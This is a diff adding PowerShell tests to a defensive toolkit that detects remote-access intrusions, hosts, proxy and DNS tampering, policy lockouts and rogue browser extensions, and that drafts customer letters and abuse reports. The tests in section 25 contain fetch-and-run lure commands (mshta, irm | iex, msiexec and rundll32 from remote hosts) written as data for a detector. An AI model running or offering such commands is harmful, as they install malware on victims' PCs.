@@ -112,7 +112,8 @@ Write-ToolkitResult -Folder $tmp -Tool Triage -ExitCode 2 -Verdict Red -Instance
     -Findings @([pscustomobject]@{ Severity = 'High'; Category = 'ScreenConnect'; Title = 't'; Detail = 'x' }) -NextStep 'n' -NextAction DryRun -SummaryPath 's'
 $j = Get-Content -Raw (Join-Path $tmp 'result.json') | ConvertFrom-Json
 Remove-Item $tmp -Recurse -Force
-Assert-Equal (($j.PSObject.Properties.Name) -join ',') 'Tool,Computer,Time,ExitCode,Verdict,DryRun,Targets,Instances,Tools,Sessions,Connections,Findings,NextStep,NextAction,SummaryPath' 'result: all fields'
+Assert-Equal ($null -eq $j.Findings[0].Fix) $true 'result: a finding without a fix says null'
+Assert-Equal (($j.PSObject.Properties.Name) -join ',') 'Tool,Computer,Time,ExitCode,Verdict,DryRun,Targets,Instances,Tools,Sessions,Connections,Findings,Timeline,Story,NextStep,NextAction,SummaryPath' 'result: all fields'
 Assert-Equal "$($j.Instances[0].ClientId) $($j.Instances[0].Trusted)" 'aaaa1111 True' 'result: single instance stays an array, trusted flag'
 Assert-Equal "$($j.Connections[0].Remote) $($j.Connections[0].State)" '1.2.3.4:443 Established' 'result: connection'
 Assert-Equal "$($j.Verdict) $($j.NextAction) $($j.ExitCode)" 'Red DryRun 2' 'result: verdict/next/exit'
@@ -172,7 +173,7 @@ Assert-Equal (Test-PatternMatch 'vacation photos' @($wl.sensitiveFileNames)) $fa
 # ===========================================================================
 # Version 2: other remote tools, removal rules, guided steps
 # ===========================================================================
-foreach ($m in 'Tools', 'Traces', 'Removal') { Import-Module (Join-Path $root "lib\RMMToolkit.$m.psm1") -Force -DisableNameChecking }
+foreach ($m in 'Settings', 'Tools', 'Traces', 'Removal', 'Report') { Import-Module (Join-Path $root "lib\RMMToolkit.$m.psm1") -Force -DisableNameChecking }
 $cfg = Import-ToolkitConfig -ConfigDir (Join-Path $root 'config')
 $recent = (Get-Date).AddDays(-1); $long = (Get-Date).AddDays(-900)
 function New-Id($Signer, $Product, $Created) { [pscustomobject]@{ Path = ''; Created = $Created; Size = 1; Product = $Product; Description = $Product; OriginalName = ''; Company = ''; Signer = $Signer } }
@@ -383,5 +384,141 @@ Assert-Equal (& $go @($scan, $rSc, $rAd, $vSc, $vAd) $null $null) '5 Scan' 'guid
 Assert-Equal (& $go @($scan, $rSc, $rAd, $vSc, $vBad) $null $null) '4 Cleanup' 'guide: something came back'
 $newScan = & $res 'Triage' 1 'Green' $false @()
 Assert-Equal (& $go @($scan, $rSc, $vSc, $newScan) $null 'Wi-Fi') '2 Summary' 'guide: a new scan starts over'
+
+# 25. Commands somebody was told to paste
+$w = $cfg.Watchlist
+$rate = { param($cmd, $where = 'Run box') Get-TypedCommandRating -Command $cmd -Where $where -Patterns $w.typedCommandPatterns -RunPatterns $w.typedRunPatterns -LurePatterns $w.typedLurePatterns }
+$fetch = 'ms' + 'hta ht' + 'tps://bait.test/x'; $pipe = 'ir' + 'm https://bait.test/x | ie' + 'x'
+foreach ($c in $fetch, "powershell -w h -c `"$pipe`"", 'cmd /c curl -o %temp%\a.bat https://bait.test/a', 'finger x@bait.test', '\\bait.test@ssl\DavWWWRoot\a', '\\203.0.113.4@80\x', 'msiexec /i https://bait.test/a.msi /qn', 'I am human: verification code 1234', 'rundll32.exe \\bait.test@80\a.dll,#1') { Assert-Equal (& $rate $c) 'High' "typed: $c" }
+foreach ($c in 'cmd', 'powershell', 'notepad', 'regedit', '\\server\share', 'control printers', 'ping 8.8.8.8', 'mstsc /v:10.0.0.5', 'C:\Users\Pat\Documents', 'https://www.example.com', 'services.msc', 'cmd /k ipconfig /all', '\\server\c$\Tools') { Assert-Equal (& $rate $c) '' "typed, normal: $c" }
+Assert-Equal (& $rate $pipe 'PowerShell') 'Medium' 'typed in PowerShell: fetch and run is worth a question'
+Assert-Equal (& $rate 'Invoke-WebRequest https://x.test/a.zip -OutFile a.zip' 'PowerShell') '' 'typed in PowerShell: a plain download is not'
+Assert-Equal (& $rate "$pipe # I am not a robot" 'PowerShell') 'High' 'typed in PowerShell: with a bait text'
+
+# 26. Hosts file, proxy, DNS
+$sum = { param($f) @($f | ForEach-Object { "$($_.Severity): $($_.Title)" }) -join ' / ' }
+$lines = '# 203.0.113.1 comment.example.com', '127.0.0.1 localhost', '::1 localhost', '0.0.0.0 ads.example.com # x', '10.0.0.5 files.company.example.com', '127.0.0.1 update.microsoft.com', '203.0.113.7 bank.example.com www.bank.example.com', "`t203.0.113.7`tbank.example.com", '192.168.1.4 nas', ''
+$f = @(Get-HostsFindings -Lines $lines -Protected $w.protectedSites -Path 'C:\h')
+Assert-Equal ($f | ForEach-Object { $_.Severity }) 'Medium Medium Info' 'hosts: blocked updates, redirected sites, ad blocker'
+Assert-Equal "$($f[0].Fix.Data.Lines -join '|') $($f[1].Fix.Data.Lines.Count) $([bool]$f[2].Fix)" '127.0.0.1 update.microsoft.com 2 False' 'hosts: the fix takes exactly the bad lines'
+Assert-Equal @(Get-HostsFindings -Lines @() -Protected $w.protectedSites).Count 0 'hosts: empty file'
+Assert-Equal @(Get-HostsFindings -Lines @('10.1.2.3 app.example.com', '0.0.0.0 0.0.0.0', '127.0.0.1 kubernetes.docker.internal') -Protected $w.protectedSites).Count 0 'hosts: own network and Docker are normal'
+$f = @(Get-ProxyFindings -Values @{ ProxyEnable = 1; ProxyServer = '203.0.113.9:8080'; AutoConfigURL = 'http://x.test/p.pac' } -Hive HKU -Path 'S-1-5-21-1\I' -User Pat)
+Assert-Equal "$($f.Count) $($f[0].Fix.Data.Changes[0].Name) $($f[0].Fix.Data.Changes[1].ClearBit) $($f[1].Fix.Data.Changes[1].ClearBit)" '2 ProxyEnable 2 4' 'proxy: server and script'
+Assert-Equal @(Get-ProxyFindings -Values @{ ProxyEnable = 0; ProxyServer = '203.0.113.9:8080' } -Hive HKU -Path x -User Pat).Count 0 'proxy: switched off is fine'
+$nic = { param($s) [pscustomobject]@{ Name = 'Wi-Fi'; Guid = '{A}'; Family = 'IPv4'; Servers = @($s -split ',') } }
+foreach ($s in '8.8.8.8,8.8.4.4', '1.1.1.1', '9.9.9.9', '192.168.1.1', '10.0.0.2,1.0.0.1') { Assert-Equal @(Get-DnsFindings -Adapters @(& $nic $s) -Known $w.knownDnsServers).Count 0 "dns: $s is normal" }
+Assert-Equal (& $sum (Get-DnsFindings -Adapters @(& $nic '8.8.8.8,203.0.113.53') -Known $w.knownDnsServers)) 'Medium: Wi-Fi asks an unusual DNS server: 203.0.113.53' 'dns: names only the odd one'
+$x = @(Get-DnsFindings -Adapters @(& $nic '8.8.8.8,203.0.113.53') -Known $w.knownDnsServers)[0].Fix
+Assert-Equal "$($x.Text)|$(@($x.Data.To).Count)" 'Go back to automatic DNS|0' 'dns: back to automatic'
+$n = & $nic '192.168.1.1,203.0.113.53'; $n | Add-Member Static $true
+$x = @(Get-DnsFindings -Adapters @($n) -Known $w.knownDnsServers)[0].Fix
+Assert-Equal "$($x.Text)|$($x.Data.To -join ',')" 'Ask only 192.168.1.1|192.168.1.1' 'dns: a fixed address keeps the good server'
+$n = & $nic '203.0.113.53'; $n | Add-Member Static $true
+$x = @(Get-DnsFindings -Adapters @($n) -Known $w.knownDnsServers)[0]
+Assert-Equal "$([bool]$x.Fix) $($x.Detail -match 'by hand, usually')" 'False True' 'dns: a fixed address is never left without a server'
+
+# 27. Policies and protections, from a pretend registry
+$reg = @{}; $read = { param($h, $p) $reg["$h\$p"] }
+Assert-Equal @(@(Get-BrowserPolicyFindings -Read $read -Hive HKLM) + @(Get-LockoutFindings -Read $read -Hive HKLM) + @(Get-ProtectionFindings -Read $read) | Where-Object { $_ }).Count 0 'policies: a clean PC'
+$sys = 'SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System'; $fw = 'SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\PublicProfile'
+$reg['HKLM\SOFTWARE\Policies\Google\Chrome\ExtensionInstallForcelist'] = @{ '1' = 'abcdefgh;https://x.test' }; $reg['HKLM\SOFTWARE\Policies\Microsoft\Edge'] = @{ HomepageLocation = 'http://x.test' }
+$reg["HKLM\$sys"] = @{ DisableTaskMgr = 1; EnableLUA = 0; DisableRegistryTools = 0 }; $reg["HKLM\$fw"] = @{ EnableFirewall = 0 }
+$f = @(Get-BrowserPolicyFindings -Read $read -Hive HKLM)
+Assert-Equal "$($f.Count) $($f[0].Title -match 'abcdefgh') $($f[1].Title)" '2 True Edge has a fixed start page: http://x.test (all users)' 'policies: forced extension and start page'
+$f = @(Get-LockoutFindings -Read $read -Hive HKLM)
+Assert-Equal "$(& $sum $f) $($f[0].Fix.On)" 'High: Task Manager is blocked (all users) True' 'policies: Task Manager blocked, ticked'
+Assert-Equal (@(Get-LockoutFindings -Read $read -Hive HKLM -Managed $true) | ForEach-Object { "$($_.Severity) $([bool]$_.Fix)" }) 'Info False' 'policies: a company may do that'
+Assert-Equal (@(Get-ProtectionFindings -Read $read) | ForEach-Object { $_.Fix.Kind }) 'Registry Firewall' 'protection: account control and firewall off'
+Assert-Equal (@(Get-ProtectionFindings -Read $read -OtherFirewall 'Norton')[1].Severity) 'Info' 'protection: another firewall is in charge'
+
+# 28. Fixes: ids, and what may be moved away
+Assert-Equal (Get-FixId 'Registry' 'HKU\S-1-5-21-1-2\x' 'v') (Get-FixId 'Registry' 'HKU\s-1-5-21-1-2.rmmtk\X' 'V') 'fix id: the same whether the user is signed in or not'
+Assert-Equal ((Get-FixId 'File' 'C:\a') -cne (Get-FixId 'File' 'C:\b') -and (Get-FixId 'File' 'C:\a') -cmatch '^fix:[0-9a-f]{12}$') $true 'fix id: one per item'
+Assert-Equal ((Get-FixId 'Registry' 'HKLM\Run\a' 'one') -cne (Get-FixId 'Registry' 'HKLM\Run\a' 'two')) $true 'fix id: another content is another item'
+foreach ($p in 'C:\Users\Pat\Downloads\Invitation.exe', 'C:\Users\Public\HideUL_x64.exe', 'C:\ProgramData\x\a.exe', 'C:\x.ps1', 'C:\Users\Pat\AppData\Local\Temp\a.vbs', 'D:\stuff\a.exe', 'C:\Users\Pat\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.lnk') { Assert-Equal (Test-FixFile $p) '' "fix file, may go: $p" }
+foreach ($p in 'C:\Windows\System32\cmd.exe', 'c:\windows', 'C:\Program Files\App\a.exe', 'C:\Program Files (x86)\App', 'C:\', 'C:\Users', 'C:\Users\Pat', 'C:\Users\Pat\', 'C:\Users\Pat\Downloads', 'C:\Users\Pat\AppData\Local', 'C:\ProgramData', 'C:\ProgramData\Microsoft', 'C:\Users\Pat\Downloads\..\..\..\Windows\a.exe', '\\server\share\a.exe', 'a.exe', '', 'C:\Users\Pat\*.exe', 'C:\$Recycle.Bin\a') { Assert-Equal ([bool](Test-FixFile $p)) $true "fix file, never: '$p'" }
+$svc = { param($name, $path) [pscustomobject]@{ Name = $name; PathName = $path } }
+Assert-Equal ([bool](New-ServiceFix (& $svc 'Helper' 'C:\ProgramData\h.exe'))) $true 'fix: a service of a stranger'
+$x = & $svc 'Helper' 'C:\ProgramData\h.exe'; $x | Add-Member StartMode 'Disabled'; $x | Add-Member State 'Stopped'
+Assert-Equal ([bool](New-ServiceFix $x)) $false 'fix: nothing to do for a service that is off already'
+$x.State = 'Running'; Assert-Equal ([bool](New-ServiceFix $x)) $true 'fix: disabled, but still running'
+Assert-Equal (New-AccountFix ([pscustomobject]@{ Name = 'Pat'; Enabled = $true; SID = 'S-1-5-21-1-2-3-1001' }) @('S-1-5-21-1-2-3-1001')) '' 'fix: never the account in use'
+Assert-Equal (New-AccountFix ([pscustomobject]@{ Name = 'Administrator'; Enabled = $true; SID = 'S-1-5-21-1-2-3-500' })) '' 'fix: never a built-in account'
+Assert-Equal ([bool](New-AccountFix ([pscustomobject]@{ Name = 'support'; Enabled = $true; SID = 'S-1-5-21-1-2-3-1005' }) @('S-1-5-21-1-2-3-1001'))) $true 'fix: another account'
+
+foreach ($p in 'Registry::HKEY_USERS\S-1-5-21-1\SOFTWARE\Run', 'HKU:\S-1-5-21-1\SOFTWARE\Run\', 'HKU\S-1-5-21-1\SOFTWARE\Run') { $k = Split-RegPath $p; Assert-Equal "$($k.Hive) $($k.Path)" 'HKU S-1-5-21-1\SOFTWARE\Run' "registry path: $p" }
+$k = Split-RegPath 'HKLM:\SOFTWARE\Run'; Assert-Equal "$($k.Hive) $($k.Path)" 'HKLM SOFTWARE\Run' 'registry path: whole PC'
+Assert-Equal (New-RunValueFix ([pscustomobject]@{ Location = 'HKU\S-1-5-21-1\SOFTWARE\Run'; Name = 'x'; Command = 'y' })).Data.Changes[0].Hive 'HKU' 'fix: startup entry of a user'
+
+# 29. The guided steps with fixes
+$fx = 'fix:aaaaaaaaaaaa'; $mix = 'sc:a', $fx
+$pFx = & $res 'Cleanup' 48 'Amber' $true @($fx); $rFx = & $res 'Cleanup' 38 'Green' $false @($fx); $vFx = & $res 'Verify' 8 'Green' $false @($fx); $uFx = & $res 'Undo' 5 'Amber' $false @($fx)
+Assert-Equal (& $go @($scan) @($fx) 'Wi-Fi') '2 DryRun' 'guide, fixes: preview first'
+Assert-Equal (& $go @($scan, $pFx) @($fx) 'Wi-Fi') '4 Cleanup' 'guide, fixes: no need to go offline'
+Assert-Equal (& $go @($scan, $pSc, $pFx) $mix 'Wi-Fi') '3 Network' 'guide, both: a remote tool among them needs the PC offline'
+Assert-Equal (& $go @($scan, $pSc, $pFx) $mix $null) '4 Cleanup' 'guide, both: previewed and offline'
+Assert-Equal (& $go @($scan, $pSc, $pFx, $rSc, $rFx, $vSc) $null $null (Get-Date).AddMinutes(-20)) '5 Verify' 'guide, both: the fixes need their check too'
+Assert-Equal (& $go @($scan, $pSc, $pFx, $rSc, $rFx, $vSc, $vFx) $null $null) '5 Scan' 'guide, both: all clean'
+$g = Get-ToolkitGuide -Results @($scan, $pFx, $rFx) -Selected $null -Online 'Wi-Fi' -BootTime ([datetime]::MinValue)
+Assert-Equal "$($g.Fixed)" $fx 'guide: knows what can be undone'
+$g = Get-ToolkitGuide -Results @($scan, $pFx, $rFx, $uFx) -Selected $null -Online 'Wi-Fi' -BootTime ([datetime]::MinValue)
+Assert-Equal "$(@($g.Fixed | Where-Object { $_ }).Count) $(@($g.Cleaned | Where-Object { $_ }).Count)" '0 0' 'guide: undone means not cleaned'
+
+# 30. What happened
+$t0 = [datetime]'2026-08-12 19:41'
+$tl = @((New-TimelineEntry -Time $t0.AddMinutes(-3) -Source 'Download' -User 'Pat' -Message 'x' -Key -Item 'Party_Invitation.exe' -From 'invite.example')
+        (New-TimelineEntry -Time $t0.AddMinutes(3) -Source 'ScreenConnect session' -User 'Guest' -Message 'connected' -Key)
+        (New-TimelineEntry -Time $t0.AddMinutes(30) -Source 'Private file opened' -User 'Pat' -Message 'Tax.pdf' -Key))
+$st = @(Get-IncidentStory -Arrivals @([pscustomobject]@{ Name = 'ScreenConnect'; Time = $t0 }) -Timeline $tl)
+Assert-Equal $st.Count 4 'story: way in, arrival, session, what was opened'
+Assert-Equal $st[0] "2026-08-12 19:38: Party_Invitation.exe was downloaded from invite.example on Pat's account." 'story: the way in'
+Assert-Equal $st[1] '2026-08-12 19:41: ScreenConnect was installed, 3 minutes later.' 'story: the arrival'
+Assert-Equal "$((Get-FindingFix ('{"Fix":{}}' | ConvertFrom-Json)))$((Get-FindingFix ('{"Fix":null}' | ConvertFrom-Json)))$((Get-FindingFix $null))" '' 'fix of a finding: empty in every way it can be empty'
+Assert-Equal @(Get-IncidentStory).Count 0 'story: nothing happened, nothing told'
+Assert-Equal (@(Get-IncidentStory -Arrivals @([pscustomobject]@{ Name = 'AnyDesk'; Time = $t0.AddDays(30) }) -Timeline $tl) -match 'downloaded').Count 0 'story: an old download is not blamed'
+Assert-Equal "$(Get-SiteName 'https://user@a.example:8080/x?y') $(Get-SiteName 'nonsense')" 'a.example ' 'story: site name'
+
+# 31. The letter and the abuse report
+$whole = { param($tool, $min, $verdict, $dry, $targets, $more = @{}) $o = [ordered]@{ Tool = $tool; Time = (& $at $min); Verdict = $verdict; DryRun = $dry; Targets = $targets; Instances = @(); Tools = @(); Sessions = @(); Findings = @(); Story = @() }; foreach ($k in $more.Keys) { $o[$k] = $more[$k] }; [pscustomobject]$o }
+$inc = @{ Instances = @([pscustomobject]@{ Id = 'a'; CallbackHost = 'bad.example'; Trusted = $false }); Story = @('2026-08-12 19:41: <b>Evil</b> & Co was installed.')
+          Tools = @([pscustomobject]@{ Key = 'teamviewer'; Name = 'TeamViewer'; Severity = 'Medium'; Trusted = $false }); Findings = @([pscustomobject]@{ Severity = 'High'; Category = 'Protection'; Title = 'Task Manager is blocked'; Fix = [pscustomobject]@{ Id = $fx } }) }
+$one = & $whole 'Triage' 60 'Red' $false @() $inc
+$l = New-CustomerLetter -Results @($one) -Computer 'PC1'
+Assert-Equal ($l -match 'Somebody could get into this computer' -and $l -match 'Aug 12, 2026, 7:41 PM') $true 'letter: found, with a readable date'
+Assert-Equal ($l -notmatch '<b>Evil' -and $l -match '&lt;b&gt;Evil') $true 'letter: names chosen by the attacker stay text'
+$job = @($one, (& $whole 'Cleanup' 40 'Green' $false @('sc:a')), (& $whole 'Cleanup' 39 'Green' $false @($fx)), (& $whole 'Verify' 20 'Green' $false @('sc:*')), (& $whole 'Verify' 19 'Green' $false @($fx)))
+$s = Get-JobSummary -Results $job
+Assert-Equal "$($s.Removed -join ',')|$($s.Fixed -join ',')|$($s.Open -join ',')|$($s.Checked)" 'ScreenConnect (connected to bad.example)|Task Manager is blocked|TeamViewer|True' 'job: removed, put right, still open, checked'
+$s = Get-JobSummary -Results ($job + (& $whole 'Undo' 10 'Amber' $false @($fx)))
+Assert-Equal "$($s.Removed.Count) $($s.Fixed.Count)" '1 0' 'job: an undone fix is not claimed'
+$l = New-CustomerLetter -Results ($job + (& $whole 'Triage' 5 'Green' $false @())) -Computer 'PC1' -Company ([pscustomobject]@{ name = 'Fix & Co'; phone = '555' })
+Assert-Equal ($l -match 'Cleaned up and checked' -and $l -match 'Fix &amp; Co' -and $l -match 'Scanned the whole computer once more') $true 'letter: the whole job after the last scan'
+Assert-Equal ((New-CustomerLetter -Results @((& $whole 'Triage' 5 'Green' $false @()))) -match 'Nothing unwanted found') $true 'letter: clean PC'
+Assert-Equal ((New-CustomerLetter -Results @()) -match 'Not checked yet') $true 'letter: no scan yet'
+$x = & $whole 'Triage' 5 'Amber' $false @(); $x.Findings = @([pscustomobject]@{ Severity = 'Medium'; Category = 'Browser'; Title = 'Chrome extension from outside the store: <Helper> (Pat)'; Detail = ''; Fix = $null }, [pscustomobject]@{ Severity = 'Low'; Category = 'Browser'; Title = 'something small'; Detail = ''; Fix = $null })
+$l = New-CustomerLetter -Results @($x)
+Assert-Equal "$($l -match 'Please check') $($l -match '&lt;Helper&gt;') $($l -match 'something small')" 'True True False' 'letter: asks about extensions that did not come from the store'
+Assert-Equal ([bool](Import-CompanyInfo -ConfigDir (Join-Path $root 'config')).reportTo) $true 'company.json: loads'
+$r = New-AbuseReport -Clients @([pscustomobject]@{ CallbackHost = 'bad.example'; CallbackPort = '8041'; ClientId = 'abc'; SessionId = 's1'; SessionType = 'Access' }) -Downloads @([pscustomobject]@{ Tool = 'screenconnect'; Name = 'Inv.exe'; Sha256 = 'FF'; From = 'https://bad.example/i' })
+Assert-Equal ($r -match 'screenconnect\.com/report-abuse' -and $r -match 'bad\.example:8041' -and $r -match 'SHA256\s+: FF' -and $r -match 'registrar') $true 'abuse report: server, client, file, own domain'
+Assert-Equal (New-AbuseReport) '' 'abuse report: nothing to report'
+
+# 32. Browsers. The Chromium sample is a real record of an extension loaded from a folder.
+Import-Module (Join-Path $root 'lib\RMMToolkit.Browser.psm1') -Force -DisableNameChecking
+$sample = { param($f) ConvertFrom-JsonText ([IO.File]::ReadAllText((Join-Path $root "tests\samples\$f"))) }
+$o = & $sample 'chrome-preferences.json'
+$x = @(ConvertFrom-ChromiumExtensions (Get-Node $o 'extensions' 'settings') | Sort-Object Severity)
+Assert-Equal (@($x | ForEach-Object { "$($_.Name)|$($_.From)|$($_.Severity)" }) -join ' / ') 'Google Translate|the store| / |a folder on this PC|Medium' 'browser: extensions, without the ones that are part of the browser'
+Assert-Equal "$($x[1].Path) $($x[1].Active) $($x[1].Added.ToUniversalTime().ToString('yyyy-MM-dd'))" 'C:\Users\Public\rmmtk-ext True 2026-12-25' 'browser: where it is and when it came'
+Assert-Equal (@(ConvertFrom-ChromiumNotifications (Get-Node $o 'profile' 'content_settings' 'exceptions' 'notifications')) | ForEach-Object { $_.Name }) 'https://alerts.example.test:443' 'browser: only sites that are allowed'
+$x = @(ConvertFrom-FirefoxExtensions (& $sample 'firefox-extensions.json'))
+Assert-Equal (@($x | ForEach-Object { "$($_.Name)|$($_.From)|$($_.Severity)" }) -join ' / ') 'uBlock Origin|the store| / PDF Helper|file:///C:/Users/Public/h.xpi|Medium' 'browser: Firefox, unsigned extension stands out'
+Assert-Equal "$(@(ConvertFrom-ChromiumExtensions $null).Count) $(@(ConvertFrom-ChromiumNotifications $null).Count) $(@(ConvertFrom-FirefoxExtensions $null).Count) $(Get-Node @{ a = 1 } 'a' 'b')" '0 0 0 ' 'browser: missing parts are fine'
+$reg = @{ 'HKLM\SOFTWARE\Policies\Mozilla\Firefox\Extensions\Install' = @{ '1' = 'https://x.test/a.xpi' }; 'HKLM\SOFTWARE\Policies\Mozilla\Firefox\Homepage' = @{ URL = 'http://x.test'; Locked = 1 } }
+Assert-Equal (& $sum (Get-BrowserPolicyFindings -Read $read -Hive HKLM)) 'Medium: Firefox installs an extension by itself: https://x.test/a.xpi (all users) / Medium: Firefox has a fixed start page: http://x.test (all users)' 'policies: Firefox'
+$fin = & $res 'Triage' 60 'Red' $false @(); $fin | Add-Member Findings @([pscustomobject]@{ Fix = [pscustomobject]@{ Id = $fx; Final = $true } })
+$g = Get-ToolkitGuide -Results @($fin, $pFx, $rFx) -Selected $null -Online 'Wi-Fi' -BootTime ([datetime]::MinValue)
+Assert-Equal "$(@($g.Fixed | Where-Object { $_ }).Count) $($g.Cleaned)" "0 $fx" 'guide: a final fix is done but not offered for undo'
 
 if ($fail) { Write-Host "`n$fail test(s) failed" -ForegroundColor Red; exit 1 } else { Write-Host "`nAll tests passed" -ForegroundColor Green }
